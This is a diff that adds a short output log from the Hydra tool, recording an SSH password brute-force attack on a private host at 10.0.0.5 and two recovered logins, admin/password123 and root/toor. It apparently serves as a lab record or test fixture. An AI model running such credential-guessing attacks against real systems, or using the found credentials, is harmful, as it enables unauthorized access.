@@ -1,0 +1,6 @@
+Hydra v9.5
+[DATA] attacking ssh://10.0.0.5:22/
+[22][ssh] 5 of 50 (admin) login attempts
+[22][ssh] host: 10.0.0.5   login: admin   password: password123
+[22][ssh] host: 10.0.0.5   login: root   password: toor
+1 of 1 target successfully completed, 2 valid passwords found
